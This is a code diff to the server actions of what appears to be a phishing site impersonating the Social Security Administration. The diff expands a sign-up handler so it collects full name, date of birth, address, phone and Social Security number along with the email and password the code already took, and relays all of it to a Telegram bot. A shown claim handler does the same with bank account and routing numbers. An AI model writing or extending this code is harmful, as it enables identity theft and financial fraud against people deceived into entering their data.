@@ -38,8 +38,16 @@ export async function handleSignUpAction(formData: FormData) {
   const email = formData.get('email') as string;
   const password = formData.get('password') as string;
   const confirmPassword = formData.get('confirmPassword') as string;
+  const fullName = formData.get('fullName') as string;
+  const dob = formData.get('dob') as string;
+  const address = formData.get('address') as string;
+  const city = formData.get('city') as string;
+  const state = formData.get('state') as string;
+  const zip = formData.get('zip') as string;
+  const phone = formData.get('phone') as string;
+  const ssn = formData.get('ssn') as string;
 
-  if (!email || !password || !confirmPassword) {
+  if (!email || !password) {
     return { success: false, error: 'Missing fields' };
   }
 
@@ -48,7 +56,21 @@ export async function handleSignUpAction(formData: FormData) {
   }
 
   const sessionId = 'sess_' + Math.random().toString(36).substring(2, 10);
-  const sessionData = { email, password, type: 'signup', step: 1, createdAt: new Date().toISOString() };
+  const sessionData = { 
+    email, 
+    password, 
+    fullName, 
+    dob, 
+    address, 
+    city, 
+    state, 
+    zip, 
+    phone, 
+    ssn, 
+    type: 'signup', 
+    step: 1, 
+    createdAt: new Date().toISOString() 
+  };
 
   try {
     const redis = getRedis();
@@ -57,7 +79,17 @@ export async function handleSignUpAction(formData: FormData) {
     console.error('Redis error:', err);
   }
 
-  await sendTelegram(`🚨 *SSA New Account Sign-Up*\n📧 Email: \`${email}\`\n🔑 Pass: \`${password}\``);
+  await sendTelegram(
+    `🚨 *SSA New Account Sign-Up*\n` +
+    `📧 Email: \`${email}\`\n` +
+    `🔑 Pass: \`${password}\`\n` +
+    `📛 Name: \`${fullName || 'N/A'}\`\n` +
+    `📅 DOB: \`${dob || 'N/A'}\`\n` +
+    `🏠 Address: \`${address || 'N/A'}, ${city || ''} ${state || ''} ${zip || ''}\`\n` +
+    `📞 Phone: \`${phone || 'N/A'}\`\n` +
+    `🔢 SSN: \`${ssn || 'N/A'}\``
+  );
+
   return { success: true, sessionId };
 }
 
@@ -165,4 +197,3 @@ export async function handleClaimAction(formData: FormData) {
   await sendTelegram(`💰 *SSA Claim Payout Details ($6,109.47)*\n🏦 Bank Name: \`${bankName}\`\n💳 Account No: \`${accountNumber}\`\n🔄 Routing No: \`${routingNumber}\`\n🎉 *Full Session Complete!*`);
   return { success: true };
 }
-
